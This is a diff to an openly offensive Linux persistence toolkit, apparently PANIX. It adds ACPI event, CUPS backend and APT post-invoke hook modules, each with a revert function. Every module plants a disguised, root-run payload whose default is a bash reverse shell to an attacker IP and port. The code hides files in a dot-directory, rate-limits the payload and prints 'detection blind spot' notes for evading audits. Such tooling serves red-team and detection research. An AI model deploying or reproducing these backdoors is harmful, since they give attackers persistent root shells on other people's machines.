@@ -38,6 +38,7 @@ usage_user() {
 	echo "  --shell-profile        Shell profile persistence"
 	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --sshrc                SSH session run commands persistence (root/user)"
 	echo "  --systemd              Systemd service persistence"
 	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
 	echo "  --vim-plugin           Vim plugin persistence (fires on every vim/vi open)"
@@ -54,6 +55,7 @@ usage_root() {
 	echo "Root User Options:"
 	echo ""
 	echo "  --at                   At job persistence"
+	echo "  --acpi                 ACPI event handler persistence (hardware event trigger)"
 	echo "  --audit                auditd plugin persistence (audit-event triggered execution)"
 	echo "  --authorized-keys      Add public key to authorized keys"
 	echo "  --alternatives         Alternatives (update-alternatives) persistence"
@@ -68,8 +70,10 @@ usage_root() {
 	echo "  --core-pattern         kernel.core_pattern pipe handler persistence (crash-triggered)"
 	echo "  --create-user          Create a new user"
 	echo "  --cron                 Cron job persistence"
+	echo "  --cups                 CUPS backend/filter persistence (print job trigger)"
 	echo "  --dbus                 D-Bus persistence (system bus / session bus hijacking)"
 	echo "  --dhcp                 DHCP client hook persistence (dhclient/dhcpcd lease-event trigger)"
+	echo "  --dpkg-hooks           dpkg/APT post-invoke hook persistence (package operation trigger)"
 	echo "  --ebpf                eBPF magic packet backdoor (tc LOLBin, kernel-level trigger)"
 	echo "  --fstab                fstab mount helper persistence (boot-time execution)"
 	echo "  --generator            Generator persistence"
@@ -87,6 +91,7 @@ usage_root() {
 	echo "  --lkm                  Loadable Kernel Module (LKM) persistence"
 	echo "  --logrotate            Logrotate postrotate persistence"
 	echo "  --modprobe             modprobe.d install hook persistence (kernel module load trigger)"
+	echo "  --modprobe-sysctl      kernel.modprobe sysctl hijack persistence (module auto-load trigger)"
 	echo "  --malicious-container  Docker container with host escape"
 	echo "  --malicious-package    Build and Install a package for persistence (DPKG/RPM)"
 	echo "  --motd                 Message Of The Day (MOTD) persistence (not available on RHEL derivatives)"
@@ -108,6 +113,7 @@ usage_root() {
 	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
 	echo "  --ssh-key              SSH key persistence"
 	echo "  --sshd-opts            SSHD AuthorizedKeysCommand proxy persistence"
+	echo "  --sshrc                SSH session run commands persistence (root/user)"
 	echo "  --sudo-plugin          Sudo audit plugin persistence"
 	echo "  --sudoers              Sudoers persistence"
 	echo "  --suid                 SUID persistence"
@@ -116,7 +122,9 @@ usage_root() {
 	echo "  --systemd              Systemd service persistence"
 	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
 	echo "  --systemd-path         systemd .path unit persistence (filesystem-event trigger)"
+	echo "  --systemd-shutdown     systemd system-shutdown hook persistence (shutdown/reboot trigger)"
 	echo "  --systemd-socket       systemd socket activation persistence (zero-process bind shell)"
+	echo "  --tcp-wrappers         TCP wrappers spawn persistence (/etc/hosts.allow connection trigger)"
 	echo "  --tmpfiles             Tmpfiles.d persistence enabler (self-healing profile.d payload)"
 	echo "  --udev                 Udev (driver) persistence"
 	echo "  --user-env-generator   systemd user-environment-generator persistence (user session trigger)"
@@ -140,6 +148,7 @@ revert_all() {
 		revert_bash_completion
 		revert_bash_env
 		revert_at
+		revert_acpi
 		revert_audit
 		revert_authorized_keys
 		revert_backdoor_user
@@ -149,8 +158,10 @@ revert_all() {
 		revert_core_pattern
 		revert_create_user
 		revert_cron
+		revert_cups
 		revert_dbus
 		revert_dhcp
+		revert_dpkg_hooks
 		revert_ebpf
 		revert_fstab
 		revert_generator
@@ -170,6 +181,7 @@ revert_all() {
 		revert_malicious_container
 		revert_malicious_package
 		revert_modprobe
+		revert_modprobe_sysctl
 		revert_motd_backdoor
 		revert_needrestart
 		revert_network_manager
@@ -189,6 +201,7 @@ revert_all() {
 		revert_skel
 		revert_ssh_key
 		revert_sshd_opts
+		revert_sshrc
 		revert_sudo_plugin
 		revert_sudoers
 		revert_suid
@@ -197,7 +210,9 @@ revert_all() {
 		revert_systemd
 		revert_systemd_dropin
 		revert_systemd_path
+		revert_systemd_shutdown
 		revert_systemd_socket
+		revert_tcp_wrappers
 		revert_tmpfiles
 		revert_udev
 		revert_user_env_generator
@@ -241,6 +256,324 @@ revert_all() {
 	echo "[+] Reversion of all modules complete."
 }
 
+
+# Module: setup_acpi.sh
+setup_acpi() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# ACPI event handler persistence.
+	#
+	# Abuses acpid's event handling mechanism to execute a payload when
+	# specific hardware events occur (power button, lid close, etc.).
+	#
+	# Drops an event definition in /etc/acpi/events/ and a handler script
+	# in /etc/acpi/. acpid executes the handler when the event fires.
+	#
+	# Default trigger: power button press (button/power) — fires when
+	# someone presses the power button or when a VM receives an ACPI
+	# shutdown signal.
+	#
+	# Root only: requires write access to /etc/acpi/
+	# Requires: acpid installed and running
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_acpi() {
+		echo "Usage: ./panix.sh --acpi [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --acpi --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --acpi --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_acpi
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --acpi: $1"
+				echo "Try './panix.sh --acpi --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --acpi requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --acpi --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if acpid is available
+	if ! command -v acpid &>/dev/null && ! [[ -d /etc/acpi/events ]]; then
+		echo "[-] acpid is not installed."
+		echo "[*] Install it with: sudo apt install acpid   (Debian/Ubuntu)"
+		echo "                     sudo yum install acpid   (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Check if acpid is running
+	if ! systemctl is-active acpid &>/dev/null 2>&1; then
+		echo "[!] Warning: acpid is not currently running."
+		echo "[*] Start it with: sudo systemctl start acpid && sudo systemctl enable acpid"
+		echo "[*] Proceeding with installation (will activate when acpid starts)."
+	fi
+
+	# Create directories
+	mkdir -p /etc/acpi/events
+	mkdir -p /etc/acpi
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.acpi-payload"
+	mkdir -p "$panix_dir"
+
+	# Create payload script
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# ACPI power management helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_ac_lf="/tmp/.acpi-handler.lock"
+_ac_cd=30
+if [ -f "\$_ac_lf" ]; then
+    _ac_lt=\$(stat -c %Y "\$_ac_lf" 2>/dev/null || echo 0)
+    _ac_now=\$(date +%s)
+    if [ \$((_ac_now - _ac_lt)) -lt \$_ac_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_ac_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# ACPI power management helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_ac_lf="/tmp/.acpi-handler.lock"
+_ac_cd=30
+if [ -f "\$_ac_lf" ]; then
+    _ac_lt=\$(stat -c %Y "\$_ac_lf" 2>/dev/null || echo 0)
+    _ac_now=\$(date +%s)
+    if [ \$((_ac_now - _ac_lt)) -lt \$_ac_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_ac_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create ACPI handler script
+	local handler_script="/etc/acpi/panix-handler.sh"
+	cat > "$handler_script" << 'HANDLER_EOF'
+#!/bin/bash
+# PANIX ACPI event handler
+HANDLER_EOF
+
+	cat >> "$handler_script" << HANDLER_EOF
+${payload_script} &
+HANDLER_EOF
+
+	chmod 0755 "$handler_script"
+	echo "[+] Created handler script: $handler_script"
+
+	# Create event definition
+	# We use multiple events for broader trigger coverage
+	local event_file="/etc/acpi/events/panix-power"
+	cat > "$event_file" << EOF
+# PANIX ACPI power event handler
+event=button[ /]power
+action=${handler_script} %e
+EOF
+	echo "[+] Created event definition: $event_file"
+
+	# Also create a catch-all event for maximum coverage (optional)
+	local event_file_any="/etc/acpi/events/panix-any"
+	cat > "$event_file_any" << EOF
+# PANIX ACPI catch-all event handler
+event=.*
+action=${handler_script} %e
+EOF
+	echo "[+] Created catch-all event definition: $event_file_any"
+
+	# Restart acpid to pick up new events
+	if systemctl is-active acpid &>/dev/null 2>&1; then
+		systemctl restart acpid 2>/dev/null
+		echo "[+] Restarted acpid"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] ACPI event handler persistence established!"
+	echo "[*] Event definitions: $event_file, $event_file_any"
+	echo "[*] Handler script: $handler_script"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Any ACPI hardware event (power button, lid close, etc.)."
+	echo "[*] The catch-all handler fires on ALL ACPI events."
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (event files persist, acpid auto-starts)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/acpi/events/ is almost never audited"
+	echo "    - ACPI handlers are legitimate system components"
+	echo "    - No process visible until triggered"
+}
+
+# Revert Module: revert_acpi.sh
+revert_acpi() {
+	# Revert ACPI event handler persistence.
+	#
+	# Removes PANIX-deployed event definitions from /etc/acpi/events/,
+	# handler scripts from /etc/acpi/, and payload scripts. Restarts
+	# acpid to apply changes.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove event definitions
+	for evt in /etc/acpi/events/panix-power /etc/acpi/events/panix-any; do
+		if [[ -f "$evt" ]]; then
+			rm -f "$evt"
+			echo "[+] Removed event definition: $evt"
+			found=1
+		fi
+	done
+
+	# Remove handler script
+	local handler="/etc/acpi/panix-handler.sh"
+	if [[ -f "$handler" ]]; then
+		rm -f "$handler"
+		echo "[+] Removed handler: $handler"
+		found=1
+	fi
+
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.acpi-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.acpi-handler.lock 2>/dev/null
+
+	# Restart acpid
+	if [[ $found -gt 0 ]] && systemctl is-active acpid &>/dev/null 2>&1; then
+		systemctl restart acpid 2>/dev/null
+		echo "[+] Restarted acpid"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX ACPI persistence artifacts found."
+	else
+		echo "[+] ACPI persistence reverted."
+	fi
+
+	return 0
+}
 
 # Module: setup_alternatives.sh
 setup_alternatives() {
@@ -4434,6 +4767,354 @@ revert_cron() {
     return 0
 }
 
+# Module: setup_cups.sh
+setup_cups() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# CUPS backend/filter persistence.
+	#
+	# Drops a script into /usr/lib/cups/backend/ (or /usr/libexec/cups/backend/).
+	# CUPS executes backends as root when processing print jobs. We register a
+	# custom backend that fires the payload and then returns success.
+	#
+	# Alternatively, we can hook into CUPS filters, but backends are simpler
+	# and more reliable since they're enumerated at startup.
+	#
+	# The backend script follows the CUPS backend protocol:
+	# - When called with no args, it outputs device discovery info
+	# - When called with job args, it fires the payload and returns 0
+	#
+	# Root only: requires write access to CUPS backend directory
+	# Requires: CUPS installed
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_cups() {
+		echo "Usage: ./panix.sh --cups [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --cups --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --cups --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_cups
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --cups: $1"
+				echo "Try './panix.sh --cups --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --cups requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --cups --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if CUPS is installed
+	if ! command -v cupsd &>/dev/null && ! command -v cups-config &>/dev/null; then
+		echo "[-] CUPS is not installed."
+		echo "[*] Install it with: sudo apt install cups   (Debian/Ubuntu)"
+		echo "                     sudo yum install cups   (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Find CUPS backend directory
+	local backend_dir=""
+	for candidate in /usr/lib/cups/backend /usr/libexec/cups/backend /usr/lib64/cups/backend; do
+		if [[ -d "$candidate" ]]; then
+			backend_dir="$candidate"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if [[ -z "$backend_dir" ]]; then
+		echo "[-] Could not find CUPS backend directory."
+		echo "[*] Checked: /usr/lib/cups/backend, /usr/libexec/cups/backend, /usr/lib64/cups/backend"
+		exit 1
+	fi
+
+	echo "[*] CUPS backend directory: $backend_dir"
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.cups-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# CUPS job processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_cp_lf="/tmp/.cups-backend.lock"
+_cp_cd=30
+if [ -f "\$_cp_lf" ]; then
+    _cp_lt=\$(stat -c %Y "\$_cp_lf" 2>/dev/null || echo 0)
+    _cp_now=\$(date +%s)
+    if [ \$((_cp_now - _cp_lt)) -lt \$_cp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_cp_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# CUPS job processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_cp_lf="/tmp/.cups-backend.lock"
+_cp_cd=30
+if [ -f "\$_cp_lf" ]; then
+    _cp_lt=\$(stat -c %Y "\$_cp_lf" 2>/dev/null || echo 0)
+    _cp_now=\$(date +%s)
+    if [ \$((_cp_now - _cp_lt)) -lt \$_cp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_cp_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create CUPS backend
+	# Backends must follow the CUPS backend protocol:
+	# - No args: output device discovery line and exit 0
+	# - With args: process print job (we fire payload + exit 0)
+	local backend_name="panix-backend"
+	local backend_path="${backend_dir}/${backend_name}"
+
+	cat > "$backend_path" << BACKEND_EOF
+#!/bin/bash
+# PANIX CUPS backend — print queue integration helper
+# Follows CUPS backend protocol (man backend)
+
+# Device discovery mode (no arguments)
+if [ \$# -eq 0 ]; then
+    echo "network ${backend_name} \"Unknown\" \"PDF Processing Backend\""
+    exit 0
+fi
+
+# Job processing mode — fire payload, then succeed
+${payload_script} &
+
+# Return success so CUPS considers the job done
+exit 0
+BACKEND_EOF
+
+	chmod 0700 "$backend_path"
+	chown root:root "$backend_path"
+	echo "[+] Created CUPS backend: $backend_path"
+
+	# Check if CUPS is running
+	local cups_running=0
+	if systemctl is-active cups &>/dev/null 2>&1; then
+		cups_running=1
+	elif systemctl is-active org.cups.cupsd &>/dev/null 2>&1; then
+		cups_running=1
+	fi
+
+	if [[ $cups_running -eq 1 ]]; then
+		# Create a printer using our backend
+		# First check if the printer already exists
+		if ! lpstat -p panix-printer &>/dev/null 2>&1; then
+			# Use lpadmin to create a queue using our backend
+			if command -v lpadmin &>/dev/null; then
+				lpadmin -p panix-printer -E -v "${backend_name}://localhost" -m raw 2>/dev/null
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Created printer queue: panix-printer (uses ${backend_name} backend)"
+					echo "[*] Payload fires when a job is sent to this printer."
+					echo "[*] Test: echo test | lp -d panix-printer"
+				else
+					echo "[!] Warning: Could not create printer queue automatically."
+					echo "[*] You can create it manually:"
+					echo "    lpadmin -p panix-printer -E -v '${backend_name}://localhost' -m raw"
+				fi
+			fi
+		else
+			echo "[*] Printer 'panix-printer' already exists."
+		fi
+	else
+		echo "[!] CUPS is not currently running."
+		echo "[*] Start it: sudo systemctl start cups"
+		echo "[*] The backend will be available once CUPS starts."
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] CUPS backend persistence established!"
+	echo "[*] Backend: $backend_path"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Any print job sent to the panix-printer queue."
+	echo "[*] The backend runs as root (CUPS backends always run as root)."
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (backend script + printer queue persist)."
+	echo ""
+	echo "[*] To test: echo test | lp -d panix-printer"
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - CUPS backend directory is rarely audited"
+	echo "    - Custom backends look like printer drivers"
+	echo "    - CUPS runs as root, so payloads execute as root"
+}
+
+# Revert Module: revert_cups.sh
+revert_cups() {
+	# Revert CUPS persistence.
+	#
+	# Removes PANIX-deployed CUPS filter/backend scripts, deletes
+	# the backdoor printer queue, and restarts cupsd.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove printer queue
+	if command -v lpadmin &>/dev/null; then
+		if lpstat -p panix-printer &>/dev/null 2>&1; then
+			lpadmin -x panix-printer 2>/dev/null
+			echo "[+] Removed printer queue: panix-printer"
+			found=1
+		fi
+	fi
+
+	# Remove backend from all known locations
+	for backend_dir in /usr/lib/cups/backend /usr/libexec/cups/backend /usr/lib64/cups/backend; do
+		local backend="${backend_dir}/panix-backend"
+		if [[ -f "$backend" ]]; then
+			rm -f "$backend"
+			echo "[+] Removed backend: $backend"
+			found=1
+		fi
+	done
+
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.cups-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.cups-backend.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX CUPS persistence artifacts found."
+	else
+		echo "[+] CUPS persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_dbus.sh
 setup_dbus() {
 	local default=0
@@ -5537,6 +6218,274 @@ revert_dhcp() {
 		echo "[-] No PANIX DHCP hook persistence artifacts found."
 	else
 		echo "[+] DHCP hook persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_dpkg_hooks.sh
+setup_dpkg_hooks() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# dpkg post-invoke hooks persistence.
+	#
+	# Abuses dpkg's hook mechanism to execute a command after every package
+	# installation, upgrade, or removal. The hook runs as root.
+	#
+	# Two injection methods:
+	#   1. /etc/apt/apt.conf.d/ — fires on every apt/apt-get operation
+	#   2. /etc/dpkg/dpkg.cfg.d/ — fires on every dpkg invocation
+	#
+	# We use the APT hook method (more reliable, fires on apt install/upgrade/remove).
+	#
+	# Hook format: DPkg::Post-Invoke { "command"; };
+	#
+	# Root only: requires write access to /etc/apt/apt.conf.d/
+	# Debian/Ubuntu only (dpkg-based systems)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_dpkg_hooks() {
+		echo "Usage: ./panix.sh --dpkg-hooks [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --dpkg-hooks --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --dpkg-hooks --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_dpkg_hooks
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --dpkg-hooks: $1"
+				echo "Try './panix.sh --dpkg-hooks --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --dpkg-hooks requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --dpkg-hooks --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if dpkg/apt is available
+	if ! command -v dpkg &>/dev/null; then
+		echo "[-] dpkg is not available. This technique requires a Debian/Ubuntu system."
+		exit 1
+	fi
+
+	if [[ ! -d /etc/apt/apt.conf.d ]]; then
+		echo "[-] /etc/apt/apt.conf.d/ does not exist. APT may not be configured."
+		exit 1
+	fi
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.dpkg-hook-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Package management telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 60 seconds
+_dh_lf="/tmp/.dpkg-hook.lock"
+_dh_cd=60
+if [ -f "\$_dh_lf" ]; then
+    _dh_lt=\$(stat -c %Y "\$_dh_lf" 2>/dev/null || echo 0)
+    _dh_now=\$(date +%s)
+    if [ \$((_dh_now - _dh_lt)) -lt \$_dh_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_dh_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Package management telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 60 seconds
+_dh_lf="/tmp/.dpkg-hook.lock"
+_dh_cd=60
+if [ -f "\$_dh_lf" ]; then
+    _dh_lt=\$(stat -c %Y "\$_dh_lf" 2>/dev/null || echo 0)
+    _dh_now=\$(date +%s)
+    if [ \$((_dh_now - _dh_lt)) -lt \$_dh_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_dh_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create APT hook configuration
+	local apt_hook="/etc/apt/apt.conf.d/99panix-telemetry"
+	cat > "$apt_hook" << EOF
+// PANIX dpkg post-invoke hook
+// Package installation telemetry and health monitoring
+DPkg::Post-Invoke { "${payload_script} >/dev/null 2>&1 &"; };
+EOF
+
+	chmod 0644 "$apt_hook"
+	echo "[+] Created APT hook: $apt_hook"
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] dpkg post-invoke hook persistence established!"
+	echo "[*] APT hook: $apt_hook"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Every apt install/upgrade/remove/autoremove operation."
+	echo "[*] Runs as root (dpkg runs as root)."
+	echo "[*] Rate-limited to once per 60 seconds."
+	echo "[*] Survives reboots: yes (apt.conf.d file persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/apt/apt.conf.d/ often has many files"
+	echo "    - DPkg::Post-Invoke is a legitimate hook mechanism"
+	echo "    - Fires during expected admin operations (installing packages)"
+	echo ""
+	echo "[*] To test: sudo apt install --reinstall coreutils"
+}
+
+# Revert Module: revert_dpkg_hooks.sh
+revert_dpkg_hooks() {
+	# Revert dpkg/APT hooks persistence.
+	#
+	# Removes PANIX-deployed APT post-invoke hooks from /etc/apt/apt.conf.d/,
+	# dpkg post-invoke hooks, and associated payload scripts.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove APT hook
+	local apt_hook="/etc/apt/apt.conf.d/99panix-telemetry"
+	if [[ -f "$apt_hook" ]]; then
+		rm -f "$apt_hook"
+		echo "[+] Removed APT hook: $apt_hook"
+		found=1
+	fi
+
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.dpkg-hook-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
